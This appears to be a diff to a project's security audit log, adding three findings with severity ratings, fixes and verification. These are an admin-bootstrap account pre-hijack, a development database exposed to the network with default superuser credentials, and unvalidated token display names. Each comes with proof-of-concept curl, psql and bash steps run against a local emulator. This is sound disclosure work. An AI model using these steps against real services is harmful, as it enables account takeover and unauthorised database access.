@@ -8,7 +8,7 @@ A finding is not a judgement on whoever wrote the code. Most of them are caught 
 
 - Proofs of concept run **only against a local instance** (`just dev`). Never against a hosted service, a teammate's machine or a system that is not ours.
 - No real accounts, passwords, tokens or user data in a proof of concept or in this file.
-- A finding that is still open on `main` and is serious (critical or high) is described here only once it is fixed. Until then it lives in a Jira task `[TTVZ][Security] …`.
+- A finding that is still open on `main` and is serious (critical or high) is described here only once it is fixed. Until then it lives in a private report, never in a public issue. Teammates use the same form as everybody else: see the [security policy](../../SECURITY.md).
 
 ## Git tags
 
@@ -37,6 +37,9 @@ The severity is our rating of the risk for this application, with the same level
 | --- | --- | --- | --- | --- | --- |
 | [F-01](#f-01-error-responses-disclose-framework-internals) | Error responses disclose framework internals | Low | Fixed in #13 | `audit/F-01-vulnerable` (`3f10685`) | `audit/F-01-fixed` (`c8d799d`) |
 | [F-02](#f-02-the-firebase-session-is-readable-from-the-run-worker) | The Firebase session is readable from the Run worker | Medium, High once Run exists | Open (fix requested in #28) | `audit/F-02-vulnerable` (`0f25014`) | — |
+| [F-03](#f-03-the-admin-bootstrap-adopts-a-strangers-account) | The admin bootstrap adopts a stranger's account | High | Fixed in #65 | `audit/F-03-vulnerable` (`50a43a4`) | `audit/F-03-fixed` (`5eb463a`) |
+| [F-04](#f-04-the-development-database-is-open-to-the-network) | The development database is open to the network | Medium | Fixed in #66 | `audit/F-04-vulnerable` (`50a43a4`) | `audit/F-04-fixed` (`2798712`) |
+| [F-05](#f-05-the-profile-claims-of-a-token-are-not-validated) | The profile claims of a token are not validated | Low | Fixed in #67 | `audit/F-05-vulnerable` (`50a43a4`) | `audit/F-05-fixed` (`75d4248`) |
 
 ## F-01: Error responses disclose framework internals
 
@@ -200,3 +203,235 @@ The session then stays in `localStorage`, which workers cannot access. A script 
 On `audit/F-02-fixed`, after a sign in with a new browser profile, the same snippet prints `The worker reads: no session`, and the user is still signed in after a reload. A browser that signed in before the fix can keep the old session in IndexedDB: clear the site data first.
 
 The fix above was tried locally on `0f25014` with this result; lint, the 74 frontend tests and the build pass.
+
+## F-03: The admin bootstrap adopts a stranger's account
+
+| | |
+| --- | --- |
+| Severity | High |
+| CWE | [CWE-283](https://cwe.mitre.org/data/definitions/283.html) Unverified Ownership |
+| CVSS 3.1 | 8.1, `AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H`, rated for the app with the admin panel |
+| Affected | First admins: `AdminAccountBootstrap` and `UserAuthorizationFilter` |
+| Found | Security audit of `main` at `50a43a4`, 24 December 2026 |
+| Vulnerable | `audit/F-03-vulnerable` → `50a43a4` |
+| Fixed | `audit/F-03-fixed` → `5eb463a`, the merge of #65 |
+
+### Description
+
+At startup, the backend creates the admins listed in `ADMIN_BOOTSTRAP_EMAILS`. Sign-up is open and nobody checks who owns an address, so a stranger can register one of these addresses before the first startup. In `50a43a4` the backend then adopts the stranger's account: it sets the bootstrap password, revokes the refresh tokens and gives the account the role `ADMIN`.
+
+The new password does not undo what the stranger prepared. An email change requested before the startup can still be completed after it:
+
+1. The stranger registers the admin's address and asks to change it to their own, but does not confirm the change yet.
+2. The backend starts and adopts the account.
+3. The stranger confirms the change. The account now has their address, so they reset its password and sign in.
+4. The backend finds the user by the Firebase uid, which is still the same, so the role is `ADMIN`.
+
+This is a variant of the *unexpired email change* attack described in [Pre-hijacked accounts](https://www.usenix.org/conference/usenixsecurity22/presentation/sudhodanan) (Sudhodanan and Paverd, 2022).
+
+### Impact
+
+A stranger without an account becomes an admin. They must know or guess an address from the list and register it before the first startup that uses it, so the attack complexity is high.
+
+`50a43a4` has no admin endpoints yet, so the role opens nothing there. But it stays in the database: once the admin panel is deployed, the stranger controls the problems, the users and the settings.
+
+### Proof of concept
+
+On `audit/F-03-vulnerable`, with `.env` copied from `.env.example`. The database and the Auth emulator must be empty: `just db-reset` deletes the local database, and the emulator forgets its accounts when it stops. Do not start the backend yet:
+
+```bash
+just db-reset
+just infra
+just auth-emulator
+```
+
+In a second terminal (bash), register the admin's address and ask to change it:
+
+```bash
+AUTH=http://127.0.0.1:9099
+auth() { curl -s "$AUTH/identitytoolkit.googleapis.com/v1/accounts:$1?key=demo" -H 'Content-Type: application/json' -d "$2"; }
+field() { node -pe "JSON.parse(require('fs').readFileSync(0)).$1"; }
+token() { auth signInWithPassword "{\"email\":\"$1\",\"password\":\"$2\",\"returnSecureToken\":true}" | field idToken; }
+code() { curl -s "$AUTH/emulator/v1/projects/demo-kodeling/oobCodes" | field 'oobCodes.at(-1).oobCode'; }
+
+auth signUp '{"email":"admin@example.com","password":"stranger-pass-1"}' > /dev/null
+auth sendOobCode "{\"requestType\":\"VERIFY_AND_CHANGE_EMAIL\",\"idToken\":\"$(token admin@example.com stranger-pass-1)\",\"newEmail\":\"stranger@example.net\"}" > /dev/null
+```
+
+Start the backend in a third terminal with `just dev-backend`. When it is up, it has adopted the account. Back in the second terminal, complete the change. The emulator's list of codes stands in for the stranger's inbox: both codes are sent to `stranger@example.net`.
+
+```bash
+auth update "{\"oobCode\":\"$(code)\"}" > /dev/null
+auth sendOobCode '{"requestType":"PASSWORD_RESET","email":"stranger@example.net"}' > /dev/null
+auth resetPassword "{\"oobCode\":\"$(code)\",\"newPassword\":\"stranger-pass-2\"}" > /dev/null
+
+api() { curl -s -w '\n%{http_code}\n' "http://localhost:8080/api/v1/$1" -H "Authorization: Bearer $(token stranger@example.net stranger-pass-2)" "${@:2}"; }
+api me/password -H 'Content-Type: application/json' -d '{"newPassword":"stranger-pass-2"}'
+sleep 2 # a sign-in in the same second as the password change is refused
+api me
+```
+
+The first answer is for the password change that every new admin must make, the second is the profile. Observed on 28 December 2026 (shortened):
+
+```text
+204
+{"id":"01a2bcae-f313-775c-9198-6ffa10682601","email":"admin@example.com","displayName":"Administrator","role":"ADMIN",…}
+200
+```
+
+Tested only on the Auth emulator, not on a real Firebase project.
+
+### Fix
+
+#65 makes two changes:
+
+- The bootstrap no longer gives the role to an existing account, unless the database already lists that account as an admin. It deletes the account and creates a new one, with a new uid.
+- `UserAuthorizationFilter` accepts an admin only if the email in the token is the one in the database. Otherwise the answer is `403`.
+
+On the emulator the second change is the one that stops the attack. The emulator ties a pending email change to the address, not to the account, so the change reaches the new account too. The new flow is described in [Creating the first admins at startup](../design/flows.md#2-creating-the-first-admins-at-startup).
+
+### Verification
+
+Checked on 28 December 2026 on `audit/F-03-fixed`, with the same steps:
+
+```text
+{"detail":"Access denied","status":403,"title":"Forbidden","type":"https://kodeling/errors/forbidden"}
+403
+{"detail":"Access denied","status":403,"title":"Forbidden","type":"https://kodeling/errors/forbidden"}
+403
+```
+
+- `AdminBootstrapServiceTest` covers the replaced account, `UserAuthorizationTest` the changed email.
+- **Accepted:** on the emulator the stranger can still move the new account to their own address, but every request from it is refused. The real admin cannot sign in until the next startup, which creates the account again.
+
+## F-04: The development database is open to the network
+
+| | |
+| --- | --- |
+| Severity | Medium |
+| CWE | [CWE-1392](https://cwe.mitre.org/data/definitions/1392.html) Use of Default Credentials, [CWE-668](https://cwe.mitre.org/data/definitions/668.html) Exposure of Resource to Wrong Sphere |
+| CVSS 3.1 | 8.8, `AV:A/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H` |
+| Affected | Development setup: the ports of PostgreSQL and of the grader in `docker-compose.yml` |
+| Found | Security audit of `main` at `50a43a4`, 24 December 2026 |
+| Vulnerable | `audit/F-04-vulnerable` → `50a43a4` |
+| Fixed | `audit/F-04-fixed` → `2798712`, the merge of #66 |
+
+### Description
+
+`docker-compose.yml` publishes PostgreSQL with `"${POSTGRES_PORT:-5432}:5432"`. Without an address in front of the port, Docker publishes it on every network interface of the machine, not only on `localhost`. The password is the one in `.env.example`, which is public, and the user `kodeling` is a superuser. The port of the grader is published in the same way.
+
+### Impact
+
+Unless a firewall blocks the port, anyone on the same network as a developer, for example on the university's Wi-Fi, can sign in to that developer's local database. They can read and change everything in it, for example give a user the role `ADMIN`. As a superuser, they can also run commands inside the container.
+
+Our rating is lower than the base score because this affects only development machines, while the container runs, and the local data is fictitious.
+
+### Proof of concept
+
+On `audit/F-04-vulnerable`, with `.env` copied from `.env.example`. Replace `192.0.2.10` with the network address of your own machine:
+
+```bash
+just infra
+docker compose ps --format '{{.Service}}: {{.Ports}}'
+docker run --rm -e PGPASSWORD=change-me postgres:18 psql -h 192.0.2.10 -U kodeling -d kodeling \
+  -c "SELECT current_user, rolsuper FROM pg_roles WHERE rolname = current_user"
+```
+
+Observed on 28 December 2026:
+
+```text
+postgres: 0.0.0.0:5432->5432/tcp
+ current_user | rolsuper
+--------------+----------
+ kodeling     | t
+(1 row)
+```
+
+### Fix
+
+#66 publishes both ports only on the loopback address:
+
+```yaml
+ports:
+  - "127.0.0.1:${POSTGRES_PORT:-5432}:5432"
+```
+
+A container created before the fix keeps its open port, also when Docker restarts it. After you pull the fix, run `just infra` once: it replaces the container and keeps the data.
+
+### Verification
+
+Checked on 28 December 2026 on `audit/F-04-fixed`, with the same commands:
+
+```text
+postgres: 127.0.0.1:5432->5432/tcp
+psql: error: connection to server at "192.0.2.10", port 5432 failed: Connection refused
+	Is the server running on that host and accepting TCP/IP connections?
+```
+
+The backend still reaches the database through `localhost`. No automated test covers this, because it is a setting of the development environment.
+
+## F-05: The profile claims of a token are not validated
+
+| | |
+| --- | --- |
+| Severity | Low |
+| CWE | [CWE-1284](https://cwe.mitre.org/data/definitions/1284.html) Improper Validation of Specified Quantity in Input, [CWE-755](https://cwe.mitre.org/data/definitions/755.html) Improper Handling of Exceptional Conditions |
+| CVSS 3.1 | 4.3, `AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:L` |
+| Affected | First request of a new user: `UserSyncService` and `UserAuthorizationFilter` |
+| Found | Security audit of `main` at `50a43a4`, 24 December 2026 |
+| Vulnerable | `audit/F-05-vulnerable` → `50a43a4` |
+| Fixed | `audit/F-05-fixed` → `75d4248`, the merge of #67 |
+
+### Description
+
+At the first request of a new user, the backend stores the email and the display name from their ID token. The signature of the token proves that Firebase issued it, not that the text in it is safe: the user chooses the display name, in the sign-up form or directly through Firebase's API. `50a43a4` checks only that the two are not empty:
+
+1. **Length:** a name of 4000 characters is stored and returned by `GET /api/v1/me`.
+2. **Control characters:** PostgreSQL does not accept a NUL character in a text. The exception leaves the filter, so the client gets a `403` "Access denied", although this was not an access decision, and every such request writes a stack trace to the log.
+
+### Impact
+
+A user can store a much longer name than any page expects, fill the log with stack traces, and get a `403` that hides the real error. The rating is Low because nobody else's data or access is affected.
+
+### Proof of concept
+
+On `audit/F-05-vulnerable`, start the app with `just dev`, with `.env` copied from `.env.example`. Then, in bash, create two users in the emulator and ask for their profiles:
+
+```bash
+auth() { curl -s "http://127.0.0.1:9099/identitytoolkit.googleapis.com/v1/accounts:$1?key=demo" -H 'Content-Type: application/json' -d "$2"; }
+field() { node -pe "JSON.parse(require('fs').readFileSync(0)).$1"; }
+
+for name in "$(printf 'A%.0s' {1..4000})" 'nul\u0000name'; do
+  user="{\"email\":\"user$RANDOM@example.com\",\"password\":\"fictitious-1\",\"displayName\":\"$name\",\"returnSecureToken\":true}"
+  token=$(auth signUp "$user" | field idToken)
+  curl -s -w '\n%{http_code}\n' http://localhost:8080/api/v1/me -H "Authorization: Bearer $token" | cut -c1-160
+done
+```
+
+Observed on 28 December 2026 (shortened):
+
+```text
+{"id":"01a2bcb0-023a-7998-bfc4-a673b445fd9b","email":"user21742@example.com","displayName":"AAAAAAAAAAAAAAAAAAAA…
+200
+{"detail":"Access denied","status":403,"title":"Forbidden","type":"https://kodeling/errors/forbidden"}
+403
+```
+
+The log of the backend shows the real cause of the second answer: `ERROR: invalid byte sequence for encoding "UTF8": 0x00`.
+
+### Fix
+
+#67 accepts an email of at most 254 characters and a display name of at most 100, both without control characters. Otherwise the answer is `400`. A database error in the filter is logged and answered with a `500` ProblemDetail, not with a `403`.
+
+### Verification
+
+Checked on 28 December 2026 on `audit/F-05-fixed`, with the same commands:
+
+```text
+{"detail":"A valid email and display name are required","status":400,"title":"Bad Request","type":"https://kodeling/errors/bad-request"}
+400
+{"detail":"A valid email and display name are required","status":400,"title":"Bad Request","type":"https://kodeling/errors/bad-request"}
+400
+```
+
+`UserSyncServiceTest` covers the length and the control characters, `UserAuthorizationFilterTest` the database error.
